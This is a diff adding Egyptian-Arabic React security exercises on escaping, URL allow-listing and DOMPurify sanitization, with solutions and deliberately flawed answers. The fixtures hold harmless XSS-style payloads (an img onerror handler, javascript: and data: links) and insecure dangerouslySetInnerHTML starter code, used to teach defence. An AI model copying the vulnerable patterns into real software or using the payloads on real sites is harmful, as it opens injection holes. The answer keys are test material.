+  return parts.map((part, i) => (
+    <Fragment key={i}>{i > 0 && <mark>{word}</mark>}{part}</Fragment>
+  ))
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}`]
+              },
+              sol: R`~~~react 220 الحل App.jsx
+import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  if (word === '') return text
+  const parts = text.split(word)
+  return parts.map((part, i) => (
+    <span key={i}>{i > 0 && <mark>{word}</mark>}{part}</span>
+  ))
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}
+~~~
+
+- [[split]] بترجّع اللي بين الكلمات، فقبل كل جزء غير الأول فيه [[<mark>]].
+- [[split('')]] بتقطّع حرف حرف، عشان كده السؤال على الفاضي الأول.
+- **الغلطة الشائعة:** تفضل على [[innerHTML]] وتهرّب [[<]] بإيدك. بتنسى واحدة، وكل واحد بييجي بعدك لازم يفتكرها.` },
+            { lvl: "تحدي", t: R`**مقال JSON، من غير HTML.** المحرر بيخزّن المقال قايمة أجزاء. دلوقتي بتتلزق string. ارسمها components: [[heading]] في [[<h3>]]، و [[text]] في [[<p>]]، و [[link]] في [[<a>]] بس لو الرابط [[http]] أو [[https]]، وإلا كلامه من غير رابط. ونوع مش معروف: ولا حاجة. (من قسم ٤)`,
+              done: R`«العنوان» رابط، و «هدية» كلام. و «<مسموحة>» باينة بالعلامات. ومفيش «فيديو».`,
+              work: { react: true, h: 240, file: "App.jsx",
+                start: R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function toHtml(b) {
+  if (b.type === 'heading') return '<h3>' + b.text + '</h3>'
+  if (b.type === 'link') return '<p><a href="' + b.url + '">' + b.text + '</a></p>'
+  return '<p>' + b.text + '</p>'
+}
+
+export default function App({ blocks = article }) {
+  return <main dangerouslySetInnerHTML={{ __html: blocks.map(toHtml).join('') }} />
+}`,
+                checks: [
+                  { say: R`العنوان والنص، والعلامات باينة حروف`, run: R`return $$('main h3').length === 1 && $('main h3').textContent === 'قبل التحليل' && text().includes('<مسموحة>')` },
+                  { say: R`رابط الخريطة شغال، و «هدية» مش رابط`, run: R`const a = $$('main a'); return a.length === 1 && a[0].textContent === 'العنوان' && a[0].href === 'https://maps.example.com/lab' && text().includes('هدية')` },
+                  { say: R`حيل في الرابط: حروف كبيرة ومسافات، ورابط بايظ`, run: R`const go = b => render(el('App', { blocks: b })); const r = await go([{ type: 'link', text: 'أ', url: ' JavaScript:void(0)' }, { type: 'link', text: 'ب', url: 'data:text/html,x' }, { type: 'link', text: 'ج', url: 'مش رابط' }, { type: 'link', text: 'د', url: 'http://a.example.com/' }]); return [...r.querySelectorAll('a')].map(a => a.textContent).join() === 'د' && ['أ', 'ب', 'ج'].every(x => r.textContent.includes(x))` },
+                  { say: R`نوع مش معروف: ولا حاجة`, run: R`const go = b => render(el('App', { blocks: b })); const r = await go([{ type: 'video', text: 'فيديو' }, { type: 'text', text: 'كلام' }]); return !r.textContent.includes('فيديو') && r.textContent.includes('كلام')` },
+                  { say: R`ومفيش HTML بيدخل من النص`, run: R`const go = b => render(el('App', { blocks: b })); const r = await go([{ type: 'text', text: '<img src="" onerror="1">' }, { type: 'heading', text: '<b>أ</b>' }]); return !r.querySelector('img, b') && r.textContent.includes('<b>أ</b>')` }
+                ],
+                bad: [
+                  { why: "[[startsWith('javascript:')]]: بيمنع واحدة، والباقي بيعدّي", code: R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  return !url.startsWith('javascript:')
+}
+
+function Block({ block }) {
+  if (block.type === 'heading') return <h3>{block.text}</h3>
+  if (block.type === 'text') return <p>{block.text}</p>
+  if (block.type === 'link') {
+    return <p>{safeUrl(block.url) ? <a href={block.url}>{block.text}</a> : block.text}</p>
+  }
+  return null
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}` },
+                  { why: "من غير فحص الرابط", code: R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  try {
+    const { protocol } = new URL(url)
+    return protocol === 'https:' || protocol === 'http:'
+  } catch {
+    return false
+  }
+}
+
+function Block({ block }) {
+  if (block.type === 'heading') return <h3>{block.text}</h3>
+  if (block.type === 'text') return <p>{block.text}</p>
+  if (block.type === 'link') {
+    return <p>{<a href={block.url}>{block.text}</a>}</p>
+  }
+  return null
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}` },
+                  { why: "النوع الغريب بيتعرض نص", code: R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  try {
+    const { protocol } = new URL(url)
+    return protocol === 'https:' || protocol === 'http:'
+  } catch {
+    return false
+  }
+}
+
+function Block({ block }) {
+  if (block.type === 'heading') return <h3>{block.text}</h3>
+  if (block.type === 'text') return <p>{block.text}</p>
+  if (block.type === 'link') {
+    return <p>{safeUrl(block.url) ? <a href={block.url}>{block.text}</a> : block.text}</p>
+  }
+  return <p>{block.text}</p>
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}` },
+                  { why: "رابط بايظ بيوقّع المقال", code: R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  const { protocol } = new URL(url)
+  return protocol === 'https:' || protocol === 'http:'
+}
+
+function Block({ block }) {
+  if (block.type === 'heading') return <h3>{block.text}</h3>
+  if (block.type === 'text') return <p>{block.text}</p>
+  if (block.type === 'link') {
+    return <p>{safeUrl(block.url) ? <a href={block.url}>{block.text}</a> : block.text}</p>
+  }
+  return null
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}` }
+                ],
+                also: [R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  return /^https?:\/\//i.test(url)
+}
+
+function Block({ block }) {
+  if (block.type === 'heading') return <h3>{block.text}</h3>
+  if (block.type === 'text') return <p>{block.text}</p>
+  if (block.type === 'link') {
+    return <p>{safeUrl(block.url) ? <a href={block.url}>{block.text}</a> : block.text}</p>
+  }
+  return null
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}`,
+                  R`const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  try {
+    const { protocol } = new URL(url)
+    return protocol === 'https:' || protocol === 'http:'
+  } catch {
+    return false
+  }
+}
+
+const views = {
+  heading: b => <h3>{b.text}</h3>,
+  text: b => <p>{b.text}</p>,
+  link: b => <p>{safeUrl(b.url) ? <a href={b.url}>{b.text}</a> : <span>{b.text}</span>}</p>,
+}
+
+function Block({ block }) {
+  return views[block.type]?.(block)
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}`]
+              },
+              sol: R`~~~react 240 الحل App.jsx
+const article = [
+  { type: 'heading', text: 'قبل التحليل' },
+  { type: 'text', text: 'صيام 8 ساعات. المية <مسموحة>.' },
+  { type: 'link', text: 'العنوان', url: 'https://maps.example.com/lab' },
+  { type: 'link', text: 'هدية', url: 'javascript:document.title="اتغيّر"' },
+  { type: 'video', text: 'فيديو' },
+]
+
+function safeUrl(url) {
+  try {
+    const { protocol } = new URL(url)
+    return protocol === 'https:' || protocol === 'http:'
+  } catch {
+    return false
+  }
+}
+
+function Block({ block }) {
+  if (block.type === 'heading') return <h3>{block.text}</h3>
+  if (block.type === 'text') return <p>{block.text}</p>
+  if (block.type === 'link') {
+    return <p>{safeUrl(block.url) ? <a href={block.url}>{block.text}</a> : block.text}</p>
+  }
+  return null
+}
+
+export default function App({ blocks = article }) {
+  return <main>{blocks.map((b, i) => <Block key={i} block={b} />)}</main>
+}
+~~~
+
+- البيانات بتقول «إيه»، والـ components بتقول «إزاي». مفيش مكان يدخل منه HTML.
+- الرابط هو الباب اللي فاضل حتى في JSX، فقايمة **مسموح**: [[http]] و [[https]].
+- [[new URL]] بتنضّف المسافات والحروف الكبيرة زي المتصفح. فاللي بيعدّي منها هو اللي المتصفح هيفتحه.
+- **الغلطة الشائعة:** تمنع [[javascript:]] بالاسم. فيه [[data:]]، ومسافة قبلها، وحروف كبيرة.` },
+            { lvl: "تطبيق", t: R`**اختبر التنضيف.** [[ArticleBody.jsx]] بتاع قسم ٢ في [[react-lab/src]] (من غير [[RETURN_TRUSTED_TYPE]]). اختبار يبعت مقال فيه التنسيق المسموح، ومعاه [[onerror]]، ورابط [[javascript:]]، و [[<form>]]، ويتأكد مين فضل ومين راح. (من قسم ٢)`,
+              done: R`أخضر. وبدّل [[DOMPurify.sanitize(html, allowed)]] بـ [[html]]: أحمر. وشيل [[allowed]] بس: أحمر برضه.`,
+              sol: R`~~~jsx src/ArticleBody.test.jsx
+import { render, screen } from '@testing-library/react'
+import { expect, it } from 'vitest'
+import { ArticleBody } from './ArticleBody'
+
+const dirty = $__bt
+  <h2>قبل التحليل</h2>
+  <p>صيام <strong>8 ساعات</strong></p>
+  <img alt="المعمل" src="lab.png" onerror="document.title = 'اتغيّر'">
+  <a href="javascript:document.title = 'اتغيّر'">هدية</a>
+  <form><input type="password"></form>
+$__bt
+
+it('التنسيق بيفضل، واللي بيشغّل كود بيروح', () => {
+  const { container } = render(<ArticleBody html={dirty} />)
+
+  expect(screen.getByRole('heading', { name: 'قبل التحليل' })).toBeVisible()
+  expect(screen.getByText('8 ساعات').tagName).toBe('STRONG')
+  expect(screen.getByAltText('المعمل')).not.toHaveAttribute('onerror')
+  expect(screen.getByText('هدية')).not.toHaveAttribute('href')
+  expect(container.querySelector('form')).toBeNull()
+})
+~~~
+
+- نص الاختبار عن اللي **فضل**. من غيره، [[sanitize]] بترجّع string فاضية كانت هتعدّي.
+- [[<form>]] هو اللي بيمسك نسيان [[allowed]]: DOMPurify لوحدها بتسيبه.
+- **الغلطة الشائعة:** تختبر إن [[<script>]] اتشال. هو أصلًا مكانش هيشتغل.` },
+            { lvl: "سريع", t: R`**كل روابط المقال في تاب جديد.** DOMPurify بتشيل [[target]] من الروابط. زوّد في [[ArticleBody.jsx]] hook بتاعها اسمه [[afterSanitizeAttributes]]، يحط [[target="_blank"]] و [[rel="noopener noreferrer"]] على كل [[<a>]] ليه [[href]]. (من قسم ٢)`,
+              done: R`[[<a href="https://lab.example.com">]] خرج ومعاه الاتنين. و [[<a href="javascript:1">]] خرج [[<a>]] من غير حاجة.`,
+              sol: R`~~~jsx src/ArticleBody.jsx، تحت allowed
+DOMPurify.addHook('afterSanitizeAttributes', node => {
+  if (node.tagName !== 'A' || !node.hasAttribute('href')) return
+  node.setAttribute('target', '_blank')
+  node.setAttribute('rel', 'noopener noreferrer')
+})
+~~~
+
+~~~text الناتج
+<a href="https://lab.example.com" target="_blank" rel="noopener noreferrer">المعمل</a>
+<a>هدية</a>
+~~~
+
+- بيشتغل بعد ما العنصر اتنضّف، فـ [[href]] اللي موجود وقتها هو السليم.
+- برّه الـ component: الـ hook بيتسجّل على DOMPurify كلها. لو كتبته جوّه، كل رسمة هتزوّد واحد.
+- **الغلطة الشائعة:** تعملها بـ [[replaceAll('<a ', '<a target="_blank" ')]] بعد التنضيف. دي آخر خطوة، وبقت string متعدّلة.` }
+          ],
+          sol: R`التانية «حساسية» بقت غامقة. والأولى خسرت كلمة «fasting» (صايم): المتصفح افتكرها عنصر، [[<fasting>]]. يعني نص عادي اتعرض HTML ضاع منه معلومة، من غير أي هجوم.`,
+          ref: [
+            { t: "react.dev: Dangerously setting the inner HTML", url: "https://react.dev/reference/react-dom/components/common#dangerously-setting-the-inner-html" },
+            { t: "React 19.3: Trusted Types support", url: "https://react.dev/blog/2026/09/09/react-19-3#trusted-types-support" },
+            { t: "DOMPurify", url: "https://github.com/cure53/DOMPurify" },
+            { t: "MDN: Trusted Types API", url: "https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API" }
+          ]
         }
       ]
     }
